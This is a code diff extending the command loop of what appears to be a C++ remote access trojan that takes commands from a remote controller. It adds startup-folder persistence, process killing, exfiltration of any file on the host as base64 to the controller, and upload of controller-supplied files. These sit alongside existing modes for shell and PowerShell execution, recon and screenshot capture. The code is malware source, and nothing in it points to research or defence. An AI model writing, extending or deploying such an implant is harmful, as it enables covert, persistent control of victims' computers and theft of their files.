@@ -86,7 +86,7 @@ int main(int argc, char** argv) {
                     std::string mode = extract_str(frame, "mode");
                     std::string cmd  = extract_str(frame, "cmd");
                     if (mode.empty()) {
-                        if (cmd == "sysinfo" || cmd == "pslist" || cmd == "recon" || cmd == "screenshot")
+                        if (cmd == "sysinfo" || cmd == "pslist" || cmd == "recon" || cmd == "screenshot" || cmd == "persist")
                             mode = cmd;
                         else if (!cmd.empty())
                             mode = "cmd";
@@ -99,11 +99,32 @@ int main(int argc, char** argv) {
                         out = list_processes();
                     } else if (mode == "recon") {
                         out = recon();
+                    } else if (mode == "kill") {
+                        unsigned long pid = std::strtoul(cmd.c_str(), nullptr, 10);
+                        out = kill_pid(pid) ? "killed" : "kill failed";
+                    } else if (mode == "persist") {
+                        out = install_startup_bat("@echo off\nstart \"\" \"%~0\"") ? "persist ok" : "persist failed";
                     } else if (mode == "screenshot") {
                         auto b64 = capture_screenshot_b64();
-                        std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"output\":\"screenshot\"}";
+                        std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"shot_" + agent_id + ".bmp\",\"output\":\"screenshot\"}";
                         net.send_frame(resp);
                         continue;
+                    } else if (mode == "download") {
+                        auto b64 = download_file_b64(cmd);
+                        if (b64.empty()) out = "download failed";
+                        else {
+                            std::string fname = cmd;
+                            auto slash = fname.find_last_of("\\/");
+                            if (slash != std::string::npos) fname = fname.substr(slash + 1);
+                            std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"" + fname + "\",\"output\":\"download\"}";
+                            net.send_frame(resp);
+                            continue;
+                        }
+                    } else if (mode == "upload") {
+                        auto chunk = extract_str(frame, "chunk_b64");
+                        auto fname = extract_str(frame, "filename");
+                        bool ok = upload_chunk(fname.empty() ? cmd : fname, chunk, false);
+                        out = ok ? "upload ok" : "upload failed";
                     } else if (mode == "ps") {
                         out = run_ps(cmd);
                     } else if (mode == "cmd" || mode == "exec") {
